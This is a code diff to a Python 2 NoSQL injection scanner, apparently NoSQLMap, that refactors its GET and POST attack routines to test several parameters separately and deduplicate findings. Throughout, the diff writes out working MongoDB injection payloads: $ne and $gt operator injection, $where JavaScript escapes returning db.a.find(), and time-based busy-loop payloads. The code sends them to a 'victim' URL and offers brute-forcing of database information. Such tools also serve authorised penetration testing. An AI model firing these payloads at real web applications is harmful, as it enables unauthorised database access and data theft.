@@ -8,6 +8,7 @@ import urllib
 import urllib2
 import string
 import nsmmongo
+import nsmdedup
 from sys import version_info
 import datetime
 import time
@@ -20,7 +21,21 @@ if version_info >= (2, 7, 9):
     ssl._create_default_https_context = ssl._create_unverified_context
 
 
-def save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack):
+TEST_NAMES = {
+    1: "PHP/ExpressJS != associative array injection",
+    2: "$where injection (string escape)",
+    3: "$where injection (integer escape)",
+    4: "$where injection string escape (single record)",
+    5: "$where injection integer escape (single record)",
+    6: "This != injection (string escape)",
+    7: "This != injection (integer escape)",
+    8: "PHP/ExpressJS > Undefined Injection",
+    9: "Javascript integer escape time based injection",
+    18: "Javascript string escape time based injection",
+}
+
+
+def save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack, registry=None):
     fo = open(savePath, "wb")
     fo.write ("Vulnerable URLs:\n")
     fo.write("\n".join(vulnAddrs))
@@ -41,6 +56,10 @@ def save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack):
     else:
         fo.write("Integer attack-Unsuccessful\n")
     fo.write("\n")
+    if registry is not None and len(registry.entries()) > 0:
+        fo.write("Injection point evidence:\n")
+        fo.write("\n".join(registry.render_evidence()))
+        fo.write("\n")
     fo.close()
 
 def args():
@@ -55,23 +74,24 @@ def args():
 def getApps(webPort,victim,uri,https,verb,requestHeaders, args = None):
     print "Web App Attacks (GET)"
     print "==============="
-    paramName = []
     global testNum
     global httpMethod
+    global uriArray
     httpMethod = "GET"
     testNum = 1
-    paramValue = []
     global vulnAddrs
     vulnAddrs = []
     global possAddrs
     possAddrs = []
-    timeVulnsStr = []
-    timeVulnsInt = []
+    global findingRegistry
+    findingRegistry = nsmdedup.FindingRegistry("GET")
+    global currentInjectionPoint
+    currentInjectionPoint = None
+    global dbInfoUriArray
+    dbInfoUriArray = None
     appUp = False
     strTbAttack = False
     intTbAttack = False
-    trueStr = False
-    trueInt = False
     global lt24
     lt24 = False
     global str24
@@ -139,211 +159,151 @@ def getApps(webPort,victim,uri,https,verb,requestHeaders, args = None):
                 raw_input("Press enter to continue...")
             return()
 
-        randomUri = buildUri(appURL,injectString, args)
-        print "URI : " + randomUri
-        req = urllib2.Request(randomUri, None, requestHeaders)
-
-        if verb == "ON":
-            print "Checking random injected parameter HTTP response size using " + randomUri +"...\n"
-        else:
-            print "Sending random parameter value..."
-
-        responseBody = getResponseBodyHandlingErrors(req)
-        randLength = int(len(responseBody))
-
-        print "Got response length of " + str(randLength) + "."
-        randNormDelta = abs(normLength - randLength)
-
-        if randNormDelta == 0:
-            print "No change in response size injecting a random parameter..\n"
-        else:
-            print "Random value variance: " + str(randNormDelta) + "\n"
-
-        if verb == "ON":
-            print "Testing Mongo PHP not equals associative array injection using " + uriArray[1] +"..."
-        else:
-            print "Test 1: PHP/ExpressJS != associative array injection"
-
-        # Test for errors returned by injection
-        req = urllib2.Request(uriArray[1], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
-        else:
-            testNum += 1
-
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo <2.4 $where all Javascript string escape attack for all records...\n"
-            print "Injecting " + uriArray[2]
-        else:
-            print "Test 2: $where injection (string escape)"
-
-        print uriArray[2]
-        req = urllib2.Request(uriArray[2], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
-
-        else:
-            testNum += 1
-
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo <2.4 $where Javascript integer escape attack for all records...\n"
-            print "Injecting " + uriArray[3]
-        else:
-            print "Test 3:  $where injection (integer escape)"
-
-        req = urllib2.Request(uriArray[3], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum +=1
-
-        else:
-            testNum +=1
-
-        # Start a single record attack in case the app expects only one record back
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo <2.4 $where all Javascript string escape attack for one record...\n"
-            print " Injecting " + uriArray[4]
-        else:
-            print "Test 4: $where injection string escape (single record)"
-
-        req = urllib2.Request(uriArray[4], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
-        else:
-            testNum += 1
-
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo <2.4 $where Javascript integer escape attack for one record...\n"
-            print " Injecting " + uriArray[5]
-        else:
-            print "Test 5: $where injection integer escape (single record)"
-
-        req = urllib2.Request(uriArray[5], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum +=1
-
-        else:
-            testNum += 1
-
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo this not equals string escape attack for all records..."
-            print " Injecting " + uriArray[6]
-        else:
-            print "Test 6: This != injection (string escape)"
-
-        req = urllib2.Request(uriArray[6], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
-        else:
-            testNum += 1
-
-        print "\n"
-        if verb == "ON":
-            print "Testing Mongo this not equals integer escape attack for all records..."
-            print " Injecting " + uriArray[7]
-        else:
-            print "Test 7: This != injection (integer escape)"
-
-        req = urllib2.Request(uriArray[7], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
-        else:
-            testNum += 1
-        print "\n"
-
-        if verb == "ON":
-            print "Testing  PHP/ExpressJS > undefined attack for all records..."
-            print "Injecting " + uriArray[8]
-
-        else:
-            print "Test 8: PHP/ExpressJS > Undefined Injection"
-
-        req = urllib2.Request(uriArray[8], None, requestHeaders)
-        errorCheck = errorTest(getResponseBodyHandlingErrors(req),testNum)
-
-        if errorCheck == False:
-            injLen = int(len(getResponseBodyHandlingErrors(req)))
-            checkResult(randLength,injLen,testNum,verb,None)
-            testNum += 1
+        injectionPoints = selectGetInjectionPoints(appURL, args)
+        if len(injectionPoints) == 0:
+            if args == None:
+                raw_input("Press enter to continue...")
+            return()
 
         if args == None:
             doTimeAttack = raw_input("Start timing based tests (y/n)? ")
         else:
-            doTimeAttack = args.doTimeAttack
+            doTimeAttack = args.doTimeAttack or "n"
 
-        if doTimeAttack.lower() == "y":
-            print "Starting Javascript string escape time based injection..."
-            req = urllib2.Request(uriArray[18], None, requestHeaders)
-            start = time.time()
-            page = getResponseBodyHandlingErrors(req)
-            end = time.time()
-            #print str(end)
-            #print str(start)
-            strTimeDelta = (int(round((end - start), 3)) - timeBase)
-            #print str(strTimeDelta)
-            if strTimeDelta > 25:
-                print "HTTP load time variance was " + str(strTimeDelta) +" seconds! Injection possible."
-                strTbAttack = True
+        for injectionPoint in injectionPoints:
+            buildUri(appURL, injectString, args,
+                     injectionPositions=[injectionPoint["index"]], silent=True)
+            currentInjectionPoint = uriInjectionPoints[0]
 
+            print "\nInjection point: " + currentInjectionPoint["fingerprint"]
+            randomUri = uriArray[0]
+            print "URI : " + randomUri
+            req = urllib2.Request(randomUri, None, requestHeaders)
+
+            if verb == "ON":
+                print "Checking random injected parameter HTTP response size using " + randomUri +"...\n"
             else:
-                print "HTTP load time variance was only " + str(strTimeDelta) + " seconds.  Injection probably didn't work."
-                strTbAttack = False
+                print "Sending random parameter value..."
 
-            print "Starting Javascript integer escape time based injection..."
-            req = urllib2.Request(uriArray[9], None, requestHeaders)
-            start = time.time()
-            page = getResponseBodyHandlingErrors(req)
-            end = time.time()
-            #print str(end)
-            #print str(start)
-            intTimeDelta = (int(round((end - start), 3)) - timeBase)
-            #print str(strTimeDelta)
-            if intTimeDelta > 25:
-                print "HTTP load time variance was " + str(intTimeDelta) +" seconds! Injection possible."
-                intTbAttack = True
+            responseBody = getResponseBodyHandlingErrors(req)
+            randLength = int(len(responseBody))
 
+            print "Got response length of " + str(randLength) + "."
+            randNormDelta = abs(normLength - randLength)
+
+            if randNormDelta == 0:
+                print "No change in response size injecting a random parameter..\n"
             else:
-                print "HTTP load time variance was only " + str(intTimeDelta) + " seconds.  Injection probably didn't work."
-                intTbAttack = False
+                print "Random value variance: " + str(randNormDelta) + "\n"
+
+            def run_payload(testNumber, testUri):
+                payloadReq = urllib2.Request(testUri, None, requestHeaders)
+                errorCheck = errorTest(getResponseBodyHandlingErrors(payloadReq), testNumber)
+                if errorCheck == False:
+                    injLen = int(len(getResponseBodyHandlingErrors(payloadReq)))
+                    checkResult(randLength, injLen, testNumber, verb, None)
+
+            if verb == "ON":
+                print "Testing Mongo PHP not equals associative array injection using " + uriArray[1] +"..."
+            else:
+                print "Test 1: PHP/ExpressJS != associative array injection"
+            run_payload(1, uriArray[1])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo <2.4 $where all Javascript string escape attack for all records...\n"
+                print "Injecting " + uriArray[2]
+            else:
+                print "Test 2: $where injection (string escape)"
+            print uriArray[2]
+            run_payload(2, uriArray[2])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo <2.4 $where Javascript integer escape attack for all records...\n"
+                print "Injecting " + uriArray[3]
+            else:
+                print "Test 3:  $where injection (integer escape)"
+            run_payload(3, uriArray[3])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo <2.4 $where all Javascript string escape attack for one record...\n"
+                print " Injecting " + uriArray[4]
+            else:
+                print "Test 4: $where injection string escape (single record)"
+            run_payload(4, uriArray[4])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo <2.4 $where Javascript integer escape attack for one record...\n"
+                print " Injecting " + uriArray[5]
+            else:
+                print "Test 5: $where injection integer escape (single record)"
+            run_payload(5, uriArray[5])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo this not equals string escape attack for all records..."
+                print " Injecting " + uriArray[6]
+            else:
+                print "Test 6: This != injection (string escape)"
+            run_payload(6, uriArray[6])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing Mongo this not equals integer escape attack for all records..."
+                print " Injecting " + uriArray[7]
+            else:
+                print "Test 7: This != injection (integer escape)"
+            run_payload(7, uriArray[7])
+
+            print "\n"
+            if verb == "ON":
+                print "Testing  PHP/ExpressJS > undefined attack for all records..."
+                print "Injecting " + uriArray[8]
+            else:
+                print "Test 8: PHP/ExpressJS > Undefined Injection"
+            run_payload(8, uriArray[8])
+
+            if doTimeAttack.lower() == "y":
+                print "Starting Javascript string escape time based injection..."
+                req = urllib2.Request(uriArray[18], None, requestHeaders)
+                start = time.time()
+                page = getResponseBodyHandlingErrors(req)
+                end = time.time()
+                strTimeDelta = (int(round((end - start), 3)) - timeBase)
+                if strTimeDelta > 25:
+                    print "HTTP load time variance was " + str(strTimeDelta) +" seconds! Injection possible."
+                    strTbAttack = True
+                else:
+                    print "HTTP load time variance was only " + str(strTimeDelta) + " seconds.  Injection probably didn't work."
+
+                print "Starting Javascript integer escape time based injection..."
+                req = urllib2.Request(uriArray[9], None, requestHeaders)
+                start = time.time()
+                page = getResponseBodyHandlingErrors(req)
+                end = time.time()
+                intTimeDelta = (int(round((end - start), 3)) - timeBase)
+                if intTimeDelta > 25:
+                    print "HTTP load time variance was " + str(intTimeDelta) +" seconds! Injection possible."
+                    intTbAttack = True
+                else:
+                    print "HTTP load time variance was only " + str(intTimeDelta) + " seconds.  Injection probably didn't work."
+
+        vulnAddrs = findingRegistry.representative_urls(nsmdedup.VULNERABLE)
+        possAddrs = findingRegistry.representative_urls(nsmdedup.POSSIBLE)
 
         if lt24 == True:
-            bfInfo = raw_input("MongoDB < 2.4 detected.  Start brute forcing database info (y/n)? ")
+            if args == None:
+                bfInfo = raw_input("MongoDB < 2.4 detected.  Start brute forcing database info (y/n)? ")
+            else:
+                bfInfo = "n"
+                print "MongoDB < 2.4 detected.  Skipping database info brute force in scripted mode."
 
-            if bfInfo.lower == "y":
+            if bfInfo.lower() == "y":
+                if dbInfoUriArray is not None:
+                    uriArray = dbInfoUriArray
                 getDBInfo()
 
 
@@ -365,6 +325,11 @@ def getApps(webPort,victim,uri,https,verb,requestHeaders, args = None):
         else:
             print "Integer attack-Unsuccessful"
 
+        if len(findingRegistry.entries()) > 0:
+            print "\n"
+            print "Injection point evidence:"
+            print "\n".join(findingRegistry.render_evidence())
+
         if args == None:
             fileOut = raw_input("Save results to file (y/n)? ")
         else:
@@ -375,7 +340,7 @@ def getApps(webPort,victim,uri,https,verb,requestHeaders, args = None):
                 savePath = raw_input("Enter output file name: ")
             else:
                 savePath = args.savePath
-            save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack)
+            save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack, findingRegistry)
 
     if args == None:
         raw_input("Press enter to continue...")
@@ -391,14 +356,20 @@ def getResponseBodyHandlingErrors(req):
     return responseBody
 
 
-def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None):
+def postApps(victim,webPort,uri,https,verb,postDataIn,requestHeaders, args = None):
     print "Web App Attacks (POST)"
     print "==============="
-    paramName = []
-    paramValue = []
     global vulnAddrs
     global httpMethod
+    global postData
+    global findingRegistry
+    global currentInjectionPoint
+    global dbInfoUriArray
     httpMethod = "POST"
+    postData = postDataIn
+    findingRegistry = nsmdedup.FindingRegistry("POST")
+    currentInjectionPoint = None
+    dbInfoUriArray = None
     vulnAddrs = []
     global possAddrs
     possAddrs = []
@@ -407,8 +378,6 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
     appUp = False
     strTbAttack = False
     intTbAttack = False
-    trueStr = False
-    trueInt = False
     global neDict
     global gtDict
     testNum = 1
@@ -465,6 +434,9 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
                 injIndex = int(args.injectedParameter)
             injOpt = str(postData.keys()[int(injIndex)-1])
             print "Injecting the " + injOpt + " parameter..."
+            currentInjectionPoint = nsmdedup.make_injection_point(
+                "POST", appURL, injOpt, "body", 0, int(injIndex) - 1)
+            print "Injection point: " + currentInjectionPoint["fingerprint"]
         except NoSQLMapException:
             if args == None:
                 raw_input("Something went wrong.  Press enter to return to the main menu...")
@@ -683,6 +655,8 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
         doTimeAttack = "N"
         if args == None:        
             doTimeAttack = raw_input("Start timing based tests (y/n)? ")
+        elif args.doTimeAttack:
+            doTimeAttack = args.doTimeAttack
 
         if doTimeAttack == "y" or doTimeAttack == "Y":
             print "Starting Javascript string escape time based injection..."
@@ -726,6 +700,9 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
                 print "HTTP load time variance was only " + str(intTimeDelta) + " seconds.  Injection probably didn't work."
                 intTbAttack = False
 
+        vulnAddrs = findingRegistry.representative_urls(nsmdedup.VULNERABLE)
+        possAddrs = findingRegistry.representative_urls(nsmdedup.POSSIBLE)
+
         print "\n"
         print "Exploitable requests:"
         print "\n".join(vulnAddrs)
@@ -744,6 +721,11 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
         else:
             print "Integer attack-Unsuccessful"
 
+        if len(findingRegistry.entries()) > 0:
+            print "\n"
+            print "Injection point evidence:"
+            print "\n".join(findingRegistry.render_evidence())
+
         if args == None:
             fileOut = raw_input("Save results to file (y/n)? ")
         else:
@@ -754,53 +736,72 @@ def postApps(victim,webPort,uri,https,verb,postData,requestHeaders, args = None)
                 savePath = raw_input("Enter output file name: ")
             else:
                 savePath = args.savePath
-            save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack)
+            save_to(savePath, vulnAddrs, possAddrs, strTbAttack,intTbAttack, findingRegistry)
     if args == None:
         raw_input("Press enter to continue...")
     return()
 
 
-def errorTest (errorCheck,testNum):
-    global possAddrs
-    global httpMethod
-    global neDict
-    global gtDict
-    global postData
+def request_for_test(testNum, postData=None):
+    if httpMethod == "GET":
+        return uriArray[testNum]
 
+    if testNum == 1 and "neDict" in globals():
+        return str(neDict)
+    if testNum == 2 and "gtDict" in globals():
+        return str(gtDict)
+    if postData is not None:
+        return str(postData)
+    if "postData" in globals():
+        return str(globals()["postData"])
+    return ""
+
+
+def record_finding(status, testNum, verb, postData=None, response_size=None,
+                   base_size=None, detail=None):
+    global currentInjectionPoint
+    global findingRegistry
+    global dbInfoUriArray
+
+    if currentInjectionPoint is None or findingRegistry is None:
+        request = request_for_test(testNum, postData)
+        if status == nsmdedup.VULNERABLE and "vulnAddrs" in globals():
+            vulnAddrs.append(request)
+        elif "possAddrs" in globals():
+            possAddrs.append(request)
+        return
+
+    request = request_for_test(testNum, postData)
+    findingRegistry.add(
+        currentInjectionPoint,
+        status,
+        request,
+        test=testNum,
+        test_name=TEST_NAMES.get(testNum),
+        payload=request,
+        response_size=response_size,
+        base_size=base_size,
+        detail=detail,
+    )
+
+    if httpMethod == "GET" and testNum in (3, 5) and dbInfoUriArray is None:
+        dbInfoUriArray = list(uriArray)
+
+
+def errorTest (errorCheck,testNum):
     if errorCheck.find('ReferenceError') != -1 or errorCheck.find('SyntaxError') != -1 or errorCheck.find('ILLEGAL') != -1:
         print "Injection returned a MongoDB Error.  Injection may be possible."
-
-        if httpMethod == "GET":
-            possAddrs.append(uriArray[testNum])
-            return True
-
-        else:
-            if testNum == 1:
-                possAddrs.append(str(neDict))
-                return True
-
-            elif testNum == 2:
-                possAddrs.append(str(gtDict))
-                return True
-
-            else:
-                possAddrs.append(str(postData))
-                return True
+        record_finding(nsmdedup.POSSIBLE, testNum, None, detail="MongoDB error in response")
+        return True
     else:
         return False
 
 
 
 def checkResult(baseSize,respSize,testNum,verb,postData):
-    global vulnAddrs
-    global possAddrs
     global lt24
     global str24
     global int24
-    global httpMethod
-    global neDict
-    global gtDict
-
 
     delta = abs(respSize - baseSize)
     if (delta >= 100) and (respSize != 0) :
@@ -809,16 +810,8 @@ def checkResult(baseSize,respSize,testNum,verb,postData):
         else:
             print "Successful injection!"
 
-        if httpMethod == "GET":
-            vulnAddrs.append(uriArray[testNum])
-        else:
-            if testNum == 1:
-                vulnAddrs.append(str(neDict))
-
-            elif testNum == 2:
-                vulnAddrs.append(str(gtDict))
-            else:
-                vulnAddrs.append(str(postData))
+        record_finding(nsmdedup.VULNERABLE, testNum, verb, postData,
+                       response_size=respSize, base_size=baseSize)
 
         if testNum == 3 or testNum == 5:
             lt24 = True
@@ -835,13 +828,8 @@ def checkResult(baseSize,respSize,testNum,verb,postData):
         else:
             print "Possible injection."
 
-        if httpMethod == "GET":
-            possAddrs.append(uriArray[testNum])
-        else:
-            if testNum == 1:
-                possAddrs.append(str(neDict))
-            else:
-                possAddrs.append(str(postData))
+        record_finding(nsmdedup.POSSIBLE, testNum, verb, postData,
+                       response_size=respSize, base_size=baseSize)
         return
 
     elif (delta == 0):
@@ -856,13 +844,8 @@ def checkResult(baseSize,respSize,testNum,verb,postData):
             print "Injected response was smaller than random response.  Injection may have worked but requires verification."
         else:
             print "Possible injection."
-        if httpMethod == "GET":
-            possAddrs.append(uriArray[testNum])
-        else:
-            if testNum == 1:
-                possAddrs.append(str(neDict))
-            else:
-                possAddrs.append(str(postData))
+        record_finding(nsmdedup.POSSIBLE, testNum, verb, postData,
+                       response_size=respSize, base_size=baseSize)
         return
 
 
@@ -898,107 +881,120 @@ def build_random_string(format, size):
         chars = string.ascii_letters + string.digits
         return ''.join(random.choice(chars) for x in range(size)) + '@' + ''.join(random.choice(chars) for x in range(size)) + '.com'
 
-def buildUri(origUri, randValue, args=None):
-    paramName = []
-    paramValue = []
-    global uriArray
-    uriArray = ["","","","","","","","","","","","","","","","","","",""]
-    injOpt = []
+def selectGetInjectionPoints(origUri, args=None):
+    base, parameters = nsmdedup.parse_url_parameters(origUri)
+    if len(parameters) == 0:
+        print "No URI parameters provided for GET request...Check your options.\n"
+        return []
 
-    #Split the string between the path and parameters, and then split each parameter
-    try:
-        split_uri = origUri.split("?")
-        params = split_uri[1].split("&")
-
-    except NoSQLMapException:
-        raw_input("Not able to parse the URL and parameters.  Check options settings.  Press enter to return to main menu...")
-        return
-
-    for item in params:
-        index = item.find("=")
-        paramName.append(item[0:index])
-        paramValue.append(item[index + 1:len(item)])
-
-    menuItem = 1
     print "List of parameters:"
-    for params in paramName:
-        print str(menuItem) + "-" + params
-        menuItem += 1
+    for index, parameter in enumerate(parameters):
+        label = parameter["name"]
+        duplicates = len([item for item in parameters if item["name"] == parameter["name"]])
+        if duplicates > 1:
+            label += "#" + str(parameter["occurrence"])
+        print str(index + 1) + "-" + label
 
-    try:
-        if args == None:
-            injIndex = raw_input("Enter parameters to inject in a comma separated list:  ")
-        else:
-            injIndex = args.params
+    if args == None:
+        injIndex = raw_input("Enter parameters to inject in a comma separated list:  ")
+    else:
+        injIndex = args.params
 
-        for params in injIndex.split(","):
-            injOpt.append(paramName[int(params)-1])
+    if injIndex is None or str(injIndex).strip() == "":
+        selected = range(len(parameters))
+    else:
+        selected = []
+        try:
+            for item in str(injIndex).split(","):
+                index = int(item.strip()) - 1
+                if index < 0 or index >= len(parameters):
+                    raise ValueError
+                if index not in selected:
+                    selected.append(index)
+        except ValueError:
+            print "Invalid parameter selection.  Check your options."
+            return []
 
-        #injOpt = str(paramName[int(injIndex)-1])
+    if len(selected) == 0:
+        return []
 
-        for params in injOpt:
-            print "Injecting the " + params + " parameter..."
+    for index in selected:
+        print "Injecting the " + parameters[index]["name"] + " parameter..."
 
-    except NoSQLMapException:
-        raw_input("Something went wrong.  Press enter to return to the main menu...")
+    return [parameters[index] for index in selected]
+
+
+def buildUri(origUri, randValue, args=None, injectionPositions=None, silent=False):
+    global uriArray
+    global uriInjectionPoints
+    uriArray = ["","","","","","","","","","","","","","","","","","",""]
+    uriInjectionPoints = []
+
+    base, parameters = nsmdedup.parse_url_parameters(origUri)
+    if len(parameters) == 0:
+        if not silent:
+            print "No URI parameters provided for GET request...Check your options.\n"
         return
 
-    x = 0
+    if injectionPositions is None:
+        points = selectGetInjectionPoints(origUri, args)
+        if len(points) == 0:
+            return
+        injectionPositions = [point["index"] for point in points]
+    else:
+        if not silent:
+            print "List of parameters:"
+            for index, parameter in enumerate(parameters):
+                print str(index + 1) + "-" + parameter["name"]
+            for position in injectionPositions:
+                print "Injecting the " + parameters[position]["name"] + " parameter..."
 
+    selected = []
+    for position in injectionPositions:
+        if position < 0 or position >= len(parameters):
+            continue
+        selected.append(position)
+        parameter = parameters[position]
+        uriInjectionPoints.append(nsmdedup.make_injection_point(
+            "GET", base, parameter["name"], parameter["location"],
+            parameter["occurrence"], position))
 
-    for item in paramName:
+    if len(selected) == 0:
+        return
 
-        if paramName[x] in injOpt:
-            uriArray[0] += paramName[x] + "=" + randValue + "&"
-            uriArray[1] += paramName[x] + "[$ne]=" + randValue + "&"
-            uriArray[2] += paramName[x] + "=a'; return db.a.find(); var dummy='!" + "&"
-            uriArray[3] += paramName[x] + "=1; return db.a.find(); var dummy=1" + "&"
-            uriArray[4] += paramName[x] + "=a'; return db.a.findOne(); var dummy='!" + "&"
-            uriArray[5] += paramName[x] + "=1; return db.a.findOne(); var dummy=1" + "&"
-            uriArray[6] += paramName[x] + "=a'; return this.a != '" + randValue + "'; var dummy='!" + "&"
-            uriArray[7] += paramName[x] + "=1; return this.a !=" + randValue + "; var dummy=1" + "&"
-            uriArray[8] += paramName[x] + "[$gt]=&"
-            uriArray[9] += paramName[x] + "=1; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy=1" + "&"
-            uriArray[10] += paramName[x] + "=a\"; return db.a.find(); var dummy='!" + "&"
-            uriArray[11] += paramName[x] + "=a\"; return this.a != '" + randValue + "'; var dummy='!" + "&"
-            uriArray[12] += paramName[x] + "=a\"; return db.a.findOne(); var dummy=\"!" + "&"
-            uriArray[13] += paramName[x] + "=a\"; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy=\"!" + "&"
-            uriArray[14] += paramName[x] + "a'; return true; var dum='a"
-            uriArray[15] += paramName[x] + "1; return true; var dum=2"
+    for position, parameter in enumerate(parameters):
+        paramName = parameter["raw_name"]
+        paramValue = parameter["raw_value"]
+
+        if position in selected:
+            uriArray[0] += paramName + "=" + randValue + "&"
+            uriArray[1] += paramName + "[$ne]=" + randValue + "&"
+            uriArray[2] += paramName + "=a'; return db.a.find(); var dummy='!" + "&"
+            uriArray[3] += paramName + "=1; return db.a.find(); var dummy=1" + "&"
+            uriArray[4] += paramName + "=a'; return db.a.findOne(); var dummy='!" + "&"
+            uriArray[5] += paramName + "=1; return db.a.findOne(); var dummy=1" + "&"
+            uriArray[6] += paramName + "=a'; return this.a != '" + randValue + "'; var dummy='!" + "&"
+            uriArray[7] += paramName + "=1; return this.a !=" + randValue + "; var dummy=1" + "&"
+            uriArray[8] += paramName + "[$gt]=&"
+            uriArray[9] += paramName + "=1; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy=1" + "&"
+            uriArray[10] += paramName + "=a\"; return db.a.find(); var dummy='!" + "&"
+            uriArray[11] += paramName + "=a\"; return this.a != '" + randValue + "'; var dummy='!" + "&"
+            uriArray[12] += paramName + "=a\"; return db.a.findOne(); var dummy=\"!" + "&"
+            uriArray[13] += paramName + "=a\"; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy=\"!" + "&"
+            uriArray[14] += paramName + "a'; return true; var dum='a"
+            uriArray[15] += paramName + "1; return true; var dum=2"
             #Add values that can be manipulated for database attacks
-            uriArray[16] += paramName[x] + "=a\'; ---"
-            uriArray[17] += paramName[x] + "=1; if ---"
-            uriArray[18] += paramName[x] + "=a'; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy='!" + "&"
+            uriArray[16] += paramName + "=a\'; ---"
+            uriArray[17] += paramName + "=1; if ---"
+            uriArray[18] += paramName + "=a'; var date = new Date(); var curDate = null; do { curDate = new Date(); } while((Math.abs(date.getTime()-curDate.getTime()))/1000 < 10); return; var dummy='!" + "&"
 
         else:
-            uriArray[0] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[1] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[2] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[3] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[4] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[5] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[6] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[7] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[8] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[9] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[10] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[11] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[12] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[13] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[14] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[15] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[16] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[17] += paramName[x] + "=" + paramValue[x] + "&"
-            uriArray[18] += paramName[x] + "=" + paramValue[x] + "&"
-        x += 1
+            for index in range(19):
+                uriArray[index] += paramName + "=" + paramValue + "&"
 
     #Clip the extra & off the end of the URL
-    x = 0
-    while x <= 18:
-#        uriArray[x]= uriArray[x][:-1]
-        uriArray[x]=split_uri[0]+"?"+urllib.quote_plus(uriArray[x][:-1])
-
-        x += 1
+    for index in range(19):
+        uriArray[index] = base + "?" + urllib.quote_plus(uriArray[index][:-1])
 
     return uriArray[0]
 
